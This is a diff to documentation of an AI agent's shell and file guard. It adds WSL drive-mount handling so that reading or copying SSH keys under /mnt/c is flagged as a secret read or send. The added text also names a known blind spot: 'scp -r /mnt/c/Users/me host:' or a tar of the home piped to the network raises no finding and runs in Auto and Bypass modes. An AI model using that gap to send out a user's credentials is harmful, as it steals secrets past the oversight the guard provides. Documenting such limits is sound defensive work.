@@ -225,7 +225,21 @@ run waits.
   with (`capabilities_core::shell_program`: `/bin/bash` when it exists, else `$SHELL`, else `/bin/sh`), from the
   folder its shell is in now (`capabilities_core::shell_cwd`, moved by each
   `cd`), the user's home and the workspace folders, spelled as the file system
-  names them. A call with no command to read is risky (`Unreadable`).
+  names them. On WSL the paths also name the drive mount (`/mnt`, and every `root`
+  of an `[automount]` section in `/etc/wsl.conf`), found once from the
+  kernel's release, WSL's own files and that file
+  (`guard_paths::machine_drive_mounts`), so a key under
+  `/mnt/c/Users/me/.ssh` is a key: `scp` of it is `send_secret` and `cat` of
+  it `read_secret`. The mount applies wherever the guards place a path: the
+  shell line, the file tools' read (the file guard) and a `file:` address,
+  not only a shell line. A mount only adds findings, since a path is judged
+  as spelled too, so a machine that reads as WSL wrongly (a Docker Desktop
+  container on the WSL2 backend) gains findings only. The Windows home is not
+  named: a key file under it is caught, but the home taken whole is not
+  (`scp -r /mnt/c/Users/me host:`, or a `tar` of it piped to the network, has
+  no finding, and runs in Auto and Bypass), and the sandbox does not hide
+  those credentials from a command. A call with no command to read
+  is risky (`Unreadable`).
 
 ## What the model reads when a call is denied
 
